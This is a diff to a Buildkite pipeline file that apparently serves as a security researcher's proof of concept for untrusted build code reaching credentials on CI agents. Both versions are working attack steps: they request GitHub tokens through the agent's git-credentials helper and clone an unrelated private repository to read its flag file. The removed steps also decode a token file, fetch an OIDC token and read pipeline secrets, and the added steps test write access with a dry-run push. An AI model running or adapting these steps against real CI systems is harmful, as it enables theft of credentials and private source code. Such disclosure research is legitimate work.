@@ -1,46 +1,31 @@
 steps:
-  - label: "outsider step 2 (credentials reach)"
+  - label: "outsider step 4 (github app credential reach)"
     agents:
-      queue: "hs-v-hosted"
+      queue: "fpq"
     command: |
       set +e
-      echo "OUTSIDER-CODE-ON-BUILDKITE-HOSTED-AGENT-2 uid=$$(id -u) host=$$(hostname) org=$$BUILDKITE_ORGANIZATION_SLUG"
-      mkdir -p /tmp/l2; cd /tmp/l2
-      echo "### git-credentials-helper: which repositories will Buildkite issue credentials for?"
-      ask() {
-        printf 'protocol=https\nhost=github.com\npath=%s\n\n' "$$1" | \
-          buildkite-agent git-credentials-helper get 2>&1 | sed -E 's/^password=(.{8}).*/password=\1...REDACTED/' 
-      }
-      for R in krishhnnhn/bk-fork-poc.git krishhnnhn/bk-private-secret.git buildkite/agent.git; do
-        echo "--- $$R"; ask "$$R"
-      done > helper.txt 2>&1
-      cat helper.txt
-      echo "### can we actually clone the UNRELATED PRIVATE repo with the issued credential?"
-      PW=$$(printf 'protocol=https\nhost=github.com\npath=krishhnnhn/bk-private-secret.git\n\n' | buildkite-agent git-credentials-helper get 2>/dev/null | sed -n 's/^password=//p')
-      if [ -n "$$PW" ]; then
-        git -c credential.helper= clone --depth 1 "https://x-access-token:$$PW@github.com/krishhnnhn/bk-private-secret.git" /tmp/l2/priv > clone.txt 2>&1
-        echo "clone rc=$$?" >> clone.txt
-        cat /tmp/l2/priv/FLAG.txt >> clone.txt 2>&1
+      echo "OUTSIDER-ON-SELFHOSTED org=$$BUILDKITE_ORGANIZATION_SLUG pipeline=$$BUILDKITE_PIPELINE_SLUG agent=$$BUILDKITE_AGENT_NAME uid=$$(id -u)"
+      echo "USE_GITHUB_APP=$$BUILDKITE_USE_GITHUB_APP_GIT_CREDENTIALS USE_PROVIDER=$$BUILDKITE_USE_REPOSITORY_PROVIDER_GIT_CREDENTIALS"
+      mkdir -p /tmp/l4; cd /tmp/l4
+      ask() { printf 'protocol=https\nhost=github.com\npath=%s\n\n' "$$1" | buildkite-agent git-credentials-helper get 2>&1; }
+      for R in krishhnnhn/bk-fork-poc.git krishhnnhn/bk-private-secret.git; do
+        echo "=== request credentials for $$R"
+        ask "$$R" | sed -E 's/^password=(.{10}).*/password=\1...[REDACTED]/'
+      done
+      echo "=== clone the UNRELATED PRIVATE repo krishhnnhn/bk-private-secret with the issued credential"
+      PW=$$(ask krishhnnhn/bk-private-secret.git | sed -n 's/^password=//p')
+      if [ -n "$$PW" ] && [ "$$PW" != "fail" ]; then
+        git -c credential.helper= clone --depth 1 "https://x-access-token:$$PW@github.com/krishhnnhn/bk-private-secret.git" /tmp/l4/priv 2>&1 | tail -3
+        echo "FLAG from the victim's unrelated private repo:"; cat /tmp/l4/priv/FLAG.txt
       else
-        echo "no password issued for the unrelated private repo" > clone.txt
+        echo "no usable credential issued (password=$${PW:-empty})"
       fi
-      cat clone.txt
-      echo "### nsc token file"
-      cp /var/run/nsc/token.json nsc-token.json 2>/dev/null; python3 -c "
-      import json,base64
-      d=json.load(open('/var/run/nsc/token.json'))
-      print('keys:',list(d.keys()))
-      for k,v in d.items():
-          if isinstance(v,str) and v.count('.')==2:
-              p=v.split('.')[1]; p+='='*(-len(p)%4)
-              print(k,'claims:',json.dumps(json.loads(base64.urlsafe_b64decode(p)))[:700])
-      " > nsctok.txt 2>&1; cat nsctok.txt
-      echo "### OIDC token for this job"
-      buildkite-agent oidc request-token --audience outsider-poc > oidc.txt 2>&1; sed -E 's/(ey[A-Za-z0-9_-]{10}).*/\1...REDACTED/' oidc.txt
-      echo "### shared volumes"
-      ls -la /gitmirror > vols.txt 2>&1; ls -la /buildkite/builds >> vols.txt 2>&1; cat vols.txt
-      echo "### buildkite secrets"
-      buildkite-agent secret get OUTSIDER_PROBE > secret.txt 2>&1; cat secret.txt
-      buildkite-agent artifact upload "*"
+      echo "=== also try pushing to it (write scope check)"
+      if [ -d /tmp/l4/priv ]; then
+        cd /tmp/l4/priv && git log --oneline -1
+        echo "outsider-was-here" > OUTSIDER_WRITE_PROBE.txt
+        git -c user.email=o@example.com -c user.name=o add -A && git -c user.email=o@example.com -c user.name=o commit -qm probe
+        git push --dry-run origin HEAD:refs/heads/outsider-write-probe 2>&1 | tail -4
+      fi
     env:
       BUILDKITE_PLUGINS: '[{"github.com/0xkrishnbaz/outsider-buildkite-plugin#main":null}]'
